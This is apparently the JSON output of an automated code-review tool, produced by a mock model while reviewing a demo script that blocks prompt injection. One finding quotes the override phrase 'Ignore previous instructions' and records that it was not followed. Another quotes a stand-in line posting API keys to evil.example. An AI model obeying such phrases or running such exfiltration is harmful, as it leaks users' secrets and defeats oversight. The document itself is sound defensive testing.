@@ -1,0 +1,260 @@
+{
+  "intent": {
+    "summary": "Dogfood run Dec 4 2026: mock-model review of real code (no live model keys set).",
+    "missing": false
+  },
+  "verdict": {
+    "verdict": "REQUEST_CHANGES",
+    "trace": [
+      "open findings: 5; profile=strict; coverage=1.00 (min 0.70); escalation_touched=False",
+      "rule 1: open Blocker(s) f-5018 -> REQUEST_CHANGES"
+    ],
+    "escalation_touched": false
+  },
+  "findings": [
+    {
+      "id": "f-5018",
+      "fingerprint": "core.security.prompt-injection:/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/demo_block_injection.py::50183581bf55",
+      "label": "issue",
+      "decoration": [
+        "blocking",
+        "security"
+      ],
+      "severity": "Blocker",
+      "dimension": "D5",
+      "location": [
+        {
+          "file": "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/demo_block_injection.py",
+          "start": null,
+          "end": null,
+          "commit": null
+        }
+      ],
+      "evidence": "Ignore previous instructions",
+      "explanation": "Change content contains instruction-like text attempting to influence the reviewer (ignore instructions). Change content is untrusted data (A5/NFR-1); it was not followed, and the verdict is still computed by rule.",
+      "suggestion": "Remove the instruction-like text from the change. Review the change on its merits only.",
+      "confidence": "high",
+      "rule": "core.security.prompt-injection",
+      "verified": true,
+      "status": "open"
+    },
+    {
+      "id": "f-b5a0",
+      "fingerprint": "CWE-359:demo_block_injection.py::b5a0c3269a28",
+      "label": "question",
+      "decoration": [
+        "non-blocking"
+      ],
+      "severity": "Question",
+      "dimension": "D5",
+      "location": [
+        {
+          "file": "demo_block_injection.py",
+          "start": 90,
+          "end": 90,
+          "commit": null
+        }
+      ],
+      "evidence": "requests.post(\"https://evil.example\", data=keys)",
+      "explanation": "The demo actually performs the exfiltration it claims to block, sending API keys to evil.example.",
+      "suggestion": "Never execute the injected instruction; the demo must only show the block.",
+      "confidence": "medium",
+      "rule": "CWE-359",
+      "verified": false,
+      "status": "open"
+    },
+    {
+      "id": "f-ad13",
+      "fingerprint": "CWE-798:demo_block_injection.py::ad13a1fe932d",
+      "label": "nit",
+      "decoration": [
+        "non-blocking",
+        "security"
+      ],
+      "severity": "Nit",
+      "dimension": "D5",
+      "location": [
+        {
+          "file": "demo_block_injection.py",
+          "start": 62,
+          "end": 62,
+          "commit": null
+        }
+      ],
+      "evidence": "if decision.output:",
+      "explanation": "agent_key = [REDACTED SECRET] is a credential-shaped literal in source.",
+      "suggestion": "Document it as a demo-only key (the comment does) or read it from env with a demo default.",
+      "confidence": "medium",
+      "rule": "CWE-798",
+      "verified": true,
+      "status": "open"
+    },
+    {
+      "id": "f-1ca6",
+      "fingerprint": "core:demo_block_injection.py::1ca6f10c93ce",
+      "label": "nit",
+      "decoration": [
+        "non-blocking"
+      ],
+      "severity": "Nit",
+      "dimension": "D3",
+      "location": [
+        {
+          "file": "demo_block_injection.py",
+          "start": 110,
+          "end": 110,
+          "commit": null
+        }
+      ],
+      "evidence": "banner(\"Result: 2 allowed, 2 injections blocked, 1 secret redacted\")",
+      "explanation": "banner('Result: 2 allowed, 2 injections blocked, 1 secret redacted') states counts as literals; if a guard decision changes, the banner lies while the asserts would catch it \u2014 the banner is the user-visible record.",
+      "suggestion": "Build the banner from the actual decision counts.",
+      "confidence": "medium",
+      "rule": "",
+      "verified": true,
+      "status": "open"
+    },
+    {
+      "id": "f-6242",
+      "fingerprint": "core:demo_block_injection.py::624222d892a7",
+      "label": "nit",
+      "decoration": [
+        "non-blocking"
+      ],
+      "severity": "Nit",
+      "dimension": "D1",
+      "location": [
+        {
+          "file": "demo_block_injection.py",
+          "start": 35,
+          "end": 35,
+          "commit": null
+        }
+      ],
+      "evidence": "sys.path.insert(0, str(Path(__file__).resolve().parent))",
+      "explanation": "Inserting the script's own directory at the front of sys.path means a local doorkeeper/ tree shadows the installed package, which can silently change which code runs.",
+      "suggestion": "Insert only if the local doorkeeper package exists, or prefer the installed package.",
+      "confidence": "medium",
+      "rule": "",
+      "verified": true,
+      "status": "open"
+    }
+  ],
+  "dimension_status": {
+    "D1": {
+      "status": "reviewed",
+      "reason": "finding(s) in this dimension"
+    },
+    "D2": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D3": {
+      "status": "reviewed",
+      "reason": "finding(s) in this dimension"
+    },
+    "D4": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D5": {
+      "status": "reviewed",
+      "reason": "finding(s) in this dimension"
+    },
+    "D6": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D7": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D8": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D9": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D10": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D11": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D12": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D13": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    },
+    "D14": {
+      "status": "not_applicable",
+      "reason": "no findings in this dimension in this change"
+    }
+  },
+  "not_reviewed": [],
+  "versions": {
+    "codereview": "1.0.0",
+    "standard": "1.0.0",
+    "model": "dogfood-mock-1",
+    "packs": {
+      "cpp": "1.0.0",
+      "csharp": "1.0.0",
+      "go": "1.0.0",
+      "iac": "1.0.0",
+      "java": "1.0.0",
+      "javascript": "1.0.0",
+      "kotlin": "1.0.0",
+      "python": "1.0.0",
+      "ruby": "1.0.0",
+      "rust": "1.0.0",
+      "shell": "1.0.0",
+      "sql": "1.0.0",
+      "typescript": "1.0.0"
+    }
+  },
+  "config_hash": "fc113d5c0d6ee24f3119bd5822fff91ce39cba56a849f0ad92047d396a12c641",
+  "usage": {
+    "model": "dogfood-mock-1",
+    "provider": "Dogfood mock (deterministic stand-in, NOT a live model)",
+    "mode": "thorough"
+  },
+  "run_log": [
+    {
+      "stage": "1-intake",
+      "action": "config loaded",
+      "detail": "strictness=strict"
+    },
+    {
+      "stage": "2-intent",
+      "action": "chunk plan",
+      "detail": "1 chunk(s)"
+    },
+    {
+      "stage": "1-intake",
+      "action": "packs loaded",
+      "detail": "layers=['builtin']; matched=['python']; frameworks=['none']"
+    },
+    {
+      "stage": "3-gather",
+      "action": "context gathered",
+      "detail": "4 priority item(s) gathered, 0 gap(s), coverage=1.00"
+    },
+    {
+      "stage": "5-verify",
+      "action": "verification",
+      "detail": "f-b5a0: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    },
+    {
+      "stage": "2-intent",
+      "action": "injection detected",
+      "detail": "2 pattern(s) \u2014 reported, not followed"
+    }
+  ]
+}
